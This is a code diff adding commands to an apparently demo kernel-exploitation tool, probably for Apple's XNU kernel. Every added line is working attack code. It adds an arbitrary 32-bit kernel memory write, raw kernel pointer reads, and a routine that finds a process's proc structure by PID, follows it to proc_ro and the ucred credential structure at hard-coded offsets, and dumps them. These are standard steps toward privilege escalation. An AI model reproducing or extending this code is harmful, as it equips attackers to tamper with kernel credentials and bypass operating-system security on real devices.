@@ -141,6 +141,59 @@ static NSString *RCDemoRunKernelCommands(NSString *text, KRWInfo info)
             int st = krw_kmax64(addr, val);
             [out appendFormat:@"km64 0x%llx 0x%llx status=%d\n",
                 addr, val, st];
+        } else if ([op isEqualToString:@"w32"] && tok.count >= 3) {
+            uint64_t addr = strtoull(tok[1].UTF8String, NULL, 0);
+            uint32_t val = (uint32_t)strtoull(tok[2].UTF8String, NULL, 0);
+            uint8_t b[4] = {(uint8_t)val, (uint8_t)(val >> 8),
+                            (uint8_t)(val >> 16), (uint8_t)(val >> 24)};
+            int st = krw_kwritebuf(addr, b, sizeof(b));
+            [out appendFormat:@"w32 0x%llx 0x%x status=%d\n", addr, val, st];
+        } else if ([op isEqualToString:@"p64"] && tok.count >= 2) {
+            uint64_t addr = strtoull(tok[1].UTF8String, NULL, 0);
+            uint64_t raw = 0;
+            int st = krw_kreadbuf(addr, &raw, sizeof(raw));
+            [out appendFormat:
+                @"p64 0x%llx status=%d raw=0x%016llx canon=0x%016llx\n",
+                addr, st, raw,
+                RCDuoWorkerCanonicalizePointer(raw)];
+        } else if ([op isEqualToString:@"self"] ||
+                   ([op isEqualToString:@"proc"] && tok.count >= 2)) {
+            pid_t want = [op isEqualToString:@"self"] ? getpid() :
+                (pid_t)strtoul(tok[1].UTF8String, NULL, 0);
+            uint64_t proc = RCDuoProcForPID(want, info.kernelSlide);
+            [out appendFormat:@"proc pid=%d proc=0x%016llx\n",
+                want, proc];
+            if (!proc) continue;
+            uint8_t nb[17] = {0};
+            if (krw_kreadbuf(proc + 0x56d, nb, 16) == KRWStatusOK)
+                [out appendFormat:@"proc.name=%s\n", (char *)nb];
+            uint64_t rawRo = 0;
+            if (krw_kreadbuf(proc + 0x18, &rawRo, 8) != KRWStatusOK) {
+                [out appendFormat:@"proc_ro read failed\n"];
+                continue;
+            }
+            uint64_t ro = RCDuoWorkerCanonicalizePointer(rawRo);
+            [out appendFormat:@"proc_ro raw=0x%016llx ro=0x%016llx\n",
+                rawRo, ro];
+            if (!ro) continue;
+            uint8_t roBuf[0x80];
+            if (krw_kreadbuf(ro, roBuf, sizeof(roBuf)) != KRWStatusOK) {
+                [out appendFormat:@"proc_ro dump failed\n"];
+                continue;
+            }
+            [out appendString:RCDemoHexDump(roBuf, sizeof(roBuf), ro)];
+            uint64_t rawCred = 0;
+            memcpy(&rawCred, roBuf + 0x30, 8);
+            uint64_t cred = RCDuoWorkerCanonicalizePointer(rawCred);
+            [out appendFormat:@"ucred raw=0x%016llx cred=0x%016llx\n",
+                rawCred, cred];
+            if (!cred) continue;
+            uint8_t cBuf[0x100];
+            if (krw_kreadbuf(cred, cBuf, sizeof(cBuf)) != KRWStatusOK) {
+                [out appendFormat:@"ucred dump failed\n"];
+                continue;
+            }
+            [out appendString:RCDemoHexDump(cBuf, sizeof(cBuf), cred)];
         } else {
             [out appendFormat:@"unknown: %@\n", line];
         }
